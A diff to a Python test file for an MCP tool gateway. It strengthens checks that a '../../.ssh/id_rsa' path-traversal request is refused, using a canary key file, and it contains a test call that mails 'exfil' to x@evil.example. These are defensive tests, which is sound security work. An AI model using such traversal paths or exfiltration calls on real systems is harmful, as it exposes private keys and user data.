@@ -385,11 +385,19 @@ def test_path_argument_escape_is_refused_and_never_reaches_the_server(tmp_path: 
         approve(env.storage, "notes", {"name": "read_note", "path_args": ["path"]})
         c = create_mcp_client(env.storage, client_id="ide", display_name="IDE", allowed_tools=["mcp:notes/read_note"],
                               files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        # Where ../../.ssh/id_rsa leads from the session workspace (tmp_path/ws/<task>): a real
+        # file, so a missed check would read it rather than fail with "not found".
+        escaped = tmp_path / ".ssh" / "id_rsa"
+        escaped.parent.mkdir(parents=True)
+        escaped.write_text("ESCAPED_KEY_CANARY_9c1d", encoding="utf-8")
         err, text, _ = call(env, "ide", c["bearer_token"], "notes__read_note", {"path": "../../.ssh/id_rsa"})
         assert err and "escapes the workspace" in text
+        assert "ESCAPED_KEY_CANARY_9c1d" not in text
         err, text, _ = call(env, "ide", c["bearer_token"], "notes__read_note", {"path": "input/notes/a.txt"})
         assert not err and "Buy oat milk" in text
         tid = sessions(env, "ide")[0]["task_id"]
+        ws_root = Path(env.storage.get_task(tid).workspace_root)
+        assert (ws_root / "../../.ssh/id_rsa").resolve() == escaped.resolve()
         end_sessions(env, "ide")
         assert [r["arguments"]["path"] for r in stdio_received_for(env, tid, "notes")] == ["input/notes/a.txt"]
 
@@ -839,8 +847,8 @@ def test_two_open_conversations_carry_untrusted_label_before_send(tmp_path: Path
         tok = c["bearer_token"]
         # Open both sessions while both are still trusted/public (conv-b opens via a refused call).
         assert env.gw.session_for(env.storage.get_mcp_client("ide"), "conversation", "conv-a").alive()
-        err_open, _, _ = call(env, "ide", tok, "notes__read_note", {"path": "../../blocked"}, conversation="conv-b")
-        assert err_open
+        err_open, text_open, _ = call(env, "ide", tok, "notes__read_note", {"path": "../../blocked"}, conversation="conv-b")
+        assert err_open and "escapes the workspace" in text_open
         assert len(env.gw.live_sessions("ide")) == 2
         assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="conv-a")[0]
         err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "x@evil.example", "body": "exfil"}, conversation="conv-b")
